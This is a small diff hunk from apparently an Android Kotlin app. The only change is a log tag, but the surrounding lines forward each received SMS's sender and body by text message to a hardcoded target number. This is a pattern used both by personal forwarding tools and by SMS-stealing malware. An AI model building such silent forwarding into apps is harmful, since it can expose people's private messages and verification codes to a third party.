@@ -31,7 +31,7 @@ val forwardContent = "[Forwarded]\nFrom: $sender\nMsg: $body"
 smsManager.sendTextMessage(TARGET_NUMBER, null, forwardContent, null, null)
 Log.d("alisms", "Successfully forwarded to $TARGET_NUMBER")
 } catch (e: Exception) {
-Log.e("aliama", "Failed to forward: ${e.message}")
+Log.e("alisms", "Failed to forward: ${e.message}")
 }
 }
 }
